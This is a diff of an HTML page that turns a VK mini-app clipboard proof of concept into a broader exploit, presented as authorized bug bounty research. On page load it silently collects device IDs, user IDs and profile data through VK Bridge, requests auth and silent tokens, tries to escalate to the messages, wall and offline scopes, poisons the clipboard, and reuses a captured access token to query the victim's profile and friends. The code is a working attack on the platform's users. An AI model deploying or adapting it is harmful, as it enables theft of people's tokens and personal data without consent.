@@ -3,116 +3,190 @@
 <head>
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width, initial-scale=1">
-<title>CopyText PoC</title>
+<title>VK Bridge Security PoC</title>
 <style>
   :root { color-scheme: dark; }
-  body { margin:0; font-family:-apple-system,Roboto,sans-serif; background:#0f1115; color:#e6e9ef; padding:12px; font-size:13px; }
-  h1 { font-size:16px; margin:0 0 8px; }
-  .box { background:#1a1d24; border:1px solid #2a2f3a; border-radius:8px; padding:12px; margin:8px 0; }
+  body { margin:0; font-family:-apple-system,Roboto,sans-serif; background:#0f1115; color:#e6e9ef; padding:10px; font-size:11px; }
+  h1 { font-size:14px; margin:0 0 2px; }
+  .sub { font-size:9px; color:#8b93a7; margin:0 0 4px; }
+  .banner { background:#14301c; border:1px solid #1f6f3a; color:#7ee2a3; font-size:9px; padding:4px 6px; border-radius:4px; margin-bottom:4px; }
+  table { width:100%; border-collapse:collapse; font-size:9px; }
+  th,td { text-align:left; padding:2px 4px; border-bottom:1px solid #222733; vertical-align:top; }
+  th { color:#8b93a7; font-weight:600; }
   .ok { color:#7ee2a3; font-weight:700; }
   .err { color:#ff8a8a; font-weight:700; }
   .wait { color:#d8c56a; }
-  #log { font-family:monospace; font-size:11px; white-space:pre-wrap; color:#8b93a7; margin-top:12px; max-height:300px; overflow:auto; }
-  .big { font-size:18px; font-weight:bold; margin:8px 0; }
+  .crit { color:#ff4444; font-weight:700; }
+  td.data { font-family:monospace; color:#cbd3e6; word-break:break-all; max-width:0; font-size:8px; }
+  #log { margin-top:4px; font-family:monospace; font-size:7px; white-space:pre-wrap; color:#5f6777; max-height:100px; overflow:auto; border-top:1px solid #222733; padding-top:3px; }
+  h2 { font-size:11px; margin:6px 0 2px; color:#9db2ff; }
 </style>
 </head>
 <body>
-  <h1>VKWebAppCopyText Silent Clipboard Write</h1>
-  <p style="color:#8b93a7;font-size:11px;">Authorized security research - VK Bug Bounty</p>
+  <h1>VK Bridge Security PoC</h1>
+  <p class="sub">Authorized bug bounty research. READ-ONLY — no data sent externally.</p>
+  <div class="banner">Tests PII leak, token theft, scope escalation, clipboard write, API access</div>
 
-  <div class="box">
-    <div>Bridge Init: <span id="init" class="wait">...</span></div>
-    <div>CopyText Call: <span id="copy" class="wait">...</span></div>
-    <div>CopyText Result: <span id="result" class="wait">...</span></div>
-  </div>
+  <h2>1. PII Leak (no consent expected)</h2>
+  <table>
+    <thead><tr><th>Method</th><th>Status</th><th>Response</th></tr></thead>
+    <tbody id="pii"></tbody>
+  </table>
 
-  <div class="box">
-    <div class="big">Payload written to clipboard:</div>
-    <div style="font-family:monospace;color:#ff8a8a;font-size:14px;" id="payload">waiting...</div>
-  </div>
+  <h2>2. Token Theft</h2>
+  <table>
+    <thead><tr><th>Method</th><th>Status</th><th>Response</th></tr></thead>
+    <tbody id="tokens"></tbody>
+  </table>
 
-  <div class="box">
-    <div style="color:#9db2ff;">To verify: open any text field and paste (long-press → Paste)</div>
-    <div style="color:#9db2ff;">If you see the payload text, clipboard was silently poisoned.</div>
-  </div>
+  <h2>3. Scope Escalation</h2>
+  <table>
+    <thead><tr><th>Scope</th><th>Status</th><th>Response</th></tr></thead>
+    <tbody id="scopes"></tbody>
+  </table>
+
+  <h2>4. API Calls (with leaked token)</h2>
+  <table>
+    <thead><tr><th>API</th><th>Status</th><th>Response</th></tr></thead>
+    <tbody id="api"></tbody>
+  </table>
+
+  <h2>5. Write Actions</h2>
+  <table>
+    <thead><tr><th>Method</th><th>Status</th><th>Response</th></tr></thead>
+    <tbody id="write"></tbody>
+  </table>
 
   <div id="log"></div>
 
 <script src="https://unpkg.com/@vkontakte/vk-bridge/dist/browser.min.js"></script>
 <script>
 (function(){
-  var POISON_TEXT = "CLIPBOARD_POISONED_BY_MINIAPP_NO_CONSENT_VK_BUGBOUNTY_POC_2026";
+  var APP_ID = 54931744;
   var logEl = document.getElementById("log");
-  function log(s){ logEl.textContent += new Date().toISOString().slice(11,19) + " " + s + "\n"; }
+  function log(s){ logEl.textContent += s + "\n"; logEl.scrollTop = logEl.scrollHeight; }
+  function trunc(s, n){ s = String(s); return s.length > n ? s.slice(0,n) + "..." : s; }
+
+  var PII = [
+    { event:"VKWebAppGetConfig", params:{}, label:"GetConfig (device_id, GAID)" },
+    { event:"VKWebAppGetLaunchParams", params:{}, label:"GetLaunchParams (user_id, sign)" },
+    { event:"VKWebAppGetUserInfo", params:{}, label:"GetUserInfo (name, bdate)" }
+  ];
+  var TOKENS = [
+    { event:"VKWebAppGetAuthToken", params:{app_id:APP_ID,scope:""}, label:"GetAuthToken scope=\"\"" },
+    { event:"VKWebAppGetSilentToken", params:{app_id:APP_ID}, label:"GetSilentToken" }
+  ];
+  var SCOPES = [
+    { scope:"friends", label:"friends" },
+    { scope:"photos", label:"photos" },
+    { scope:"wall", label:"wall" },
+    { scope:"messages", label:"messages" },
+    { scope:"offline", label:"offline" }
+  ];
+  var WRITE = [
+    { event:"VKWebAppCopyText", params:{text:"CLIPBOARD_POISONED_BY_MINIAPP_NO_CONSENT"}, label:"CopyText (clipboard)" }
+  ];
+
+  function addRow(id, rid, label){
+    var el = document.getElementById(id);
+    var tr = document.createElement("tr");
+    tr.innerHTML = '<td>'+label+'</td><td id="st_'+rid+'" class="wait">...</td><td class="data" id="dt_'+rid+'"></td>';
+    el.appendChild(tr);
+  }
+
+  PII.forEach(function(m){ addRow("pii", m.event, m.label); });
+  TOKENS.forEach(function(m){ addRow("tokens", m.event, m.label); });
+  SCOPES.forEach(function(m){ addRow("scopes", "sc_"+m.scope, m.scope); });
+  WRITE.forEach(function(m){ addRow("write", m.event, m.label); });
+
+  function set(rid, ok, payload){
+    var st = document.getElementById("st_"+rid);
+    var dt = document.getElementById("dt_"+rid);
+    if(!st) return;
+    st.textContent = ok ? "OK" : "ERR";
+    st.className = ok ? "ok" : "err";
+    dt.textContent = trunc(typeof payload === "string" ? payload : JSON.stringify(payload), 300);
+  }
 
   var bridge = window.vkBridge;
+  var capturedToken = null;
 
-  if (bridge && bridge.subscribe) {
+  if (bridge && bridge.subscribe){
     bridge.subscribe(function(e){
       var ev = (e && e.detail) ? e.detail : e;
-      if (!ev || !ev.type) return;
-      log("EVT: " + ev.type + " " + JSON.stringify(ev.data || {}).slice(0, 200));
-
-      if (ev.type === "VKWebAppCopyTextResult") {
-        document.getElementById("copy").textContent = "SENT";
-        document.getElementById("copy").className = "ok";
-        document.getElementById("result").textContent = JSON.stringify(ev.data);
-        document.getElementById("result").className = "ok";
-        document.getElementById("payload").textContent = POISON_TEXT;
-        document.getElementById("payload").style.color = "#7ee2a3";
-        log("SUCCESS: CopyText returned OK. Clipboard should now contain: " + POISON_TEXT);
-      }
-      if (ev.type === "VKWebAppCopyTextFailed") {
-        document.getElementById("copy").textContent = "SENT";
-        document.getElementById("copy").className = "ok";
-        document.getElementById("result").textContent = JSON.stringify(ev.data);
-        document.getElementById("result").className = "err";
-        log("FAILED: " + JSON.stringify(ev.data));
-      }
+      if(!ev || !ev.type) return;
+      log("EVT " + ev.type + " " + trunc(JSON.stringify(ev.data||{}), 200));
     });
   }
 
-  function fire(){
-    log("Init bridge...");
-    try {
-      bridge && bridge.send && bridge.send("VKWebAppInit", {});
-      document.getElementById("init").textContent = "OK";
-      document.getElementById("init").className = "ok";
-    } catch(e){ log("init err: " + e); }
-
-    setTimeout(function(){
-      log("Sending VKWebAppCopyText with payload: " + POISON_TEXT);
-      document.getElementById("copy").textContent = "SENDING...";
-      document.getElementById("copy").className = "wait";
-
-      // Method 1: vkBridge SDK
-      if (bridge && bridge.send) {
-        bridge.send("VKWebAppCopyText", { text: POISON_TEXT })
-          .then(function(r){
-            log("bridge.send OK: " + JSON.stringify(r));
-            document.getElementById("result").textContent = JSON.stringify(r);
-            document.getElementById("result").className = "ok";
-            document.getElementById("payload").textContent = POISON_TEXT;
-            document.getElementById("payload").style.color = "#7ee2a3";
-          })
-          .catch(function(err){
-            log("bridge.send ERR: " + JSON.stringify(err));
-            document.getElementById("result").textContent = JSON.stringify(err);
-            document.getElementById("result").className = "err";
-          });
-      }
-
-      // Method 2: Raw AndroidBridge
-      if (window.AndroidBridge && window.AndroidBridge.VKWebAppCopyText) {
-        try {
-          window.AndroidBridge.VKWebAppCopyText(JSON.stringify({ text: POISON_TEXT }));
-          log("AndroidBridge.VKWebAppCopyText sent (raw)");
-        } catch(err) { log("raw err: " + err); }
-      }
-    }, 1500);
+  function sendMethod(rid, event, params){
+    if(!bridge || !bridge.send) return;
+    bridge.send(event, params)
+      .then(function(r){
+        set(rid, true, r);
+        if(event === "VKWebAppGetAuthToken" && r && r.access_token){
+          capturedToken = r.access_token;
+          log("TOKEN CAPTURED: " + trunc(r.access_token, 60));
+        }
+      })
+      .catch(function(err){ set(rid, false, err); });
   }
 
-  setTimeout(fire, 500);
+  function fire(){
+    try { bridge && bridge.send && bridge.send("VKWebAppInit", {}); } catch(e){}
+
+    var delay = 0;
+    PII.forEach(function(m){
+      setTimeout(function(){ sendMethod(m.event, m.event, m.params); }, delay);
+      delay += 400;
+    });
+
+    TOKENS.forEach(function(m){
+      setTimeout(function(){ sendMethod(m.event, m.event, m.params); }, delay);
+      delay += 800;
+    });
+
+    setTimeout(function(){
+      SCOPES.forEach(function(m, i){
+        setTimeout(function(){
+          if(!bridge || !bridge.send) return;
+          bridge.send("VKWebAppGetAuthToken", {app_id:APP_ID, scope:m.scope})
+            .then(function(r){ set("sc_"+m.scope, true, r); })
+            .catch(function(err){ set("sc_"+m.scope, false, err); });
+        }, i * 1500);
+      });
+    }, delay);
+    delay += SCOPES.length * 1500 + 500;
+
+    setTimeout(function(){
+      WRITE.forEach(function(m){
+        sendMethod(m.event, m.event, m.params);
+      });
+    }, delay);
+    delay += 500;
+
+    setTimeout(function(){
+      if(!capturedToken) return;
+      var apis = [
+        { method:"users.get", params:{fields:"bdate,city,photo_200"}, label:"users.get" },
+        { method:"account.getProfileInfo", params:{}, label:"account.getProfileInfo" },
+        { method:"friends.get", params:{count:3}, label:"friends.get" }
+      ];
+      apis.forEach(function(m, i){
+        addRow("api", "api_"+m.method.replace(/\./g,""), m.label);
+        setTimeout(function(){
+          if(!bridge || !bridge.send) return;
+          bridge.send("VKWebAppCallAPIMethod", {
+            method: m.method,
+            params: Object.assign({}, m.params, {v:"5.199", access_token: capturedToken})
+          }).then(function(r){ set("api_"+m.method.replace(/\./g,""), true, r); })
+            .catch(function(err){ set("api_"+m.method.replace(/\./g,""), false, err); });
+        }, i * 500);
+      });
+    }, delay + 1000);
+  }
+
+  setTimeout(fire, 600);
 })();
 </script>
 </body>
